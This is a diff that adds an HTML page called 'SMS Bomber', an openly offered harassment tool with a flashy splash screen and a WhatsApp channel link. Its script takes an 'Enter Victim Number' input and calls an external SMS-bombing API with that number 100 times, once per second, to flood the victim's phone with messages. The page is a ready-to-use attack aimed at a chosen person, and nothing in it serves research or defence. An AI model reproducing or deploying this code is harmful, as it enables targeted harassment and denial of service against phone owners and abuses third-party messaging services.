@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>SMS BOMBER BY SHEZI</title>
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;700&display=swap" rel="stylesheet">
+  <style>
+    body {
+      font-family: 'Poppins', sans-serif;
+      background: #0e0e0e;
+      color: #fff;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+      margin: 0;
+      overflow: hidden;
+      background-image: radial-gradient(circle at top left, rgba(159,0,255,0.2), transparent 30%), 
+                        radial-gradient(circle at bottom right, rgba(0,255,255,0.2), transparent 30%);
+    }
+
+    h1 {
+      font-size: 28px;
+      text-align: center;
+      margin-bottom: 20px;
+      background: linear-gradient(90deg, #ff00ff, #9f00ff, #00ffff);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+    }
+
+    /* === Splash Screen === */
+    #splash {
+      position: fixed;
+      top: 0;
+      left: 0;
+      height: 100%;
+      width: 100%;
+      background: #0e0e0e;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 9999;
+    }
+
+    #splash h1 {
+      font-size: 32px;
+      white-space: nowrap;
+      border-right: 3px solid #0ff;
+      overflow: hidden;
+      width: 0;
+      animation: typing 3s steps(25, end) forwards, blink 0.7s infinite;
+    }
+
+    #splash h2 {
+      opacity: 0;
+      margin-top: 10px;
+      font-size: 18px;
+      color: #aaa;
+      animation: fadeIn 2s ease-in-out forwards;
+      animation-delay: 3s;
+    }
+
+    @keyframes typing {
+      from { width: 0 }
+      to { width: 100% }
+    }
+
+    @keyframes blink {
+      50% { border-color: transparent }
+    }
+
+    @keyframes fadeIn {
+      to { opacity: 1 }
+    }
+
+    .loading-bar {
+      width: 200px;
+      height: 8px;
+      background: rgba(255,255,255,0.2);
+      border-radius: 5px;
+      margin-top: 20px;
+      overflow: hidden;
+    }
+
+    .loading-fill {
+      height: 100%;
+      width: 0%;
+      background: linear-gradient(90deg, #ff00ff, #00ffff);
+      animation: load 4s linear forwards;
+      animation-delay: 3s;
+    }
+
+    @keyframes load {
+      from { width: 0% }
+      to { width: 100% }
+    }
+
+    /* === Main Content Hidden Initially === */
+    #main {
+      display: none;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .rotating-avatar {
+      width: 150px;
+      height: 150px;
+      margin: 20px auto;
+      border: 6px solid #00fff7;
+      border-radius: 50%;
+      overflow: hidden;
+      box-shadow: 0 0 30px #00fff7;
+      animation: rotate 6s linear infinite;
+    }
+
+    .rotating-avatar img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+    }
+
+    @keyframes rotate {
+      from { transform: rotate(0deg); }
+      to { transform: rotate(360deg); }
+    }
+
+    .container {
+      background: rgba(20,20,30,0.5);
+      backdrop-filter: blur(12px);
+      border-radius: 25px;
+      border: 1px solid rgba(255,255,255,0.2);
+      box-shadow: 0 0 20px rgba(0,255,255,0.2);
+      padding: 30px;
+      max-width: 400px;
+      width: 100%;
+      text-align: center;
+    }
+
+    input {
+      width: 100%;
+      padding: 12px;
+      margin-top: 10px;
+      border: none;
+      border-radius: 15px;
+      background: rgba(0,0,0,0.4);
+      color: #0ff;
+      outline: none;
+    }
+
+    input:focus {
+      border: 2px solid #0ff;
+      box-shadow: 0 0 10px #0ff;
+    }
+
+    .btn {
+      margin-top: 15px;
+      padding: 12px 20px;
+      border-radius: 50px;
+      font-size: 16px;
+      cursor: pointer;
+      transition: transform 0.2s;
+      border: none;
+      background: linear-gradient(90deg, #ff00ff, #9f00ff);
+      color: white;
+      box-shadow: 0 0 15px #ff00ff;
+    }
+
+    .btn:hover {
+      transform: scale(1.05);
+    }
+
+    .response {
+      margin-top: 20px;
+      background: #111;
+      padding: 15px;
+      border-radius: 10px;
+      font-size: 14px;
+      box-shadow: 0 0 10px rgba(255,255,255,0.1);
+    }
+
+    .join-btn {
+      margin-top: 20px;
+      padding: 12px 30px;
+      border-radius: 50px;
+      background: #25D366;
+      color: white;
+      font-weight: bold;
+      text-decoration: none;
+      display: inline-block;
+      box-shadow: 0 0 15px #25D366;
+      transition: transform 0.2s;
+    }
+
+    .join-btn:hover {
+      transform: scale(1.05);
+    }
+
+    footer {
+      margin-top: 30px;
+      text-align: center;
+      font-size: 14px;
+      color: #aaa;
+    }
+  </style>
+</head>
+<body>
+  <!-- Splash Screen -->
+  <div id="splash">
+    <h1>⚡ SHEZI SMS BOMBER⚡</h1>
+    <h2>By Night-Howler</h2>
+    <!-- 💠 Rotating Profile Image -->
+<div class="rotating-avatar">
+  <img src="https://i.ibb.co/dw1GGFVD/IMG-20250621-WA0079.jpg" alt="Profile Image">
+</div>
+
+<style>
+.rotating-avatar {
+  width: 150px;
+  height: 150px;
+  margin: 20px auto;
+  border: 6px solid #00fff7;
+  border-radius: 50%;
+  overflow: hidden;
+  box-shadow: 0 0 20px #00fff7;
+  animation: rotate 6s linear infinite;
+}
+
+.rotating-avatar img {
+  width: 100%;
+  height: 100%;
+  object-fit: cover;
+}
+
+@keyframes rotate {
+  from { transform: rotate(0deg); }
+  to { transform: rotate(360deg); }
+}
+</style>
+    <div class="loading-bar"><div class="loading-fill"></div></div>
+  </div>
+
+  <!-- Main Content -->
+  <div id="main">
+    <h1>⚡ SMS Bomber By DEVIL SHEZI⚡</h1>
+
+    <div class="rotating-avatar">
+      <img src="https://i.ibb.co/dw1GGFVD/IMG-20250621-WA0079.jpg" alt="Profile Image">
+    </div>
+
+    <div class="container">
+      <label>🔥 Enter Victim Number 🔥</label>
+      <input type="text" id="numberInput" placeholder="e.g. 03XXXXXXXXX">
+      <button class="btn" onclick="startBomb()">🚀 Start Bombing</button>
+
+      <div class="response" id="responseBox">
+        Response will appear here...
+      </div>
+
+      <a href="https://whatsapp.com/channel/0029VbBvVVFLdQeiRYnxqE3h" target="_blank" class="join-btn">📢 Join Our WhatsApp Channel</a>
+    </div>
+   
+    <footer>© 2025 | Created by <strong>MS-HA4K3R</strong> 🔥</footer>
+  </div>
+
+  <script>
+    // Hide splash after animation
+    setTimeout(() => {
+      document.getElementById("splash").style.display = "none";
+      document.getElementById("main").style.display = "flex";
+    }, 7500); // 7.5 sec total
+
+    function startBomb() {
+      const number = document.getElementById("numberInput").value;
+      const responseBox = document.getElementById("responseBox");
+
+      if (!number) {
+        responseBox.innerText = "⚠️ Please enter a number!";
+        return;
+      }
+
+      responseBox.innerText = "🚀 Bombing started...";
+
+      let count = 0;
+      function sendRequest() {
+        if (count >= 100) { 
+          responseBox.innerText = "✅ 100 SMS Sent Successfully!";
+          return;
+        }
+
+        fetch(`https://shadowscriptz.xyz/public_apis/smsbomberapi.php?num=${number}`)
+          .then(res => res.text())
+          .then(data => {
+            responseBox.innerText = `✅ SMS Sent`;
+          })
+          .catch(err => {
+            responseBox.innerText = "❌ Error: " + err;
+          });
+
+        count++;
+        setTimeout(sendRequest, 1000);
+      }
+
+      sendRequest();
+    }
+  </script>
+</body>
+</html>
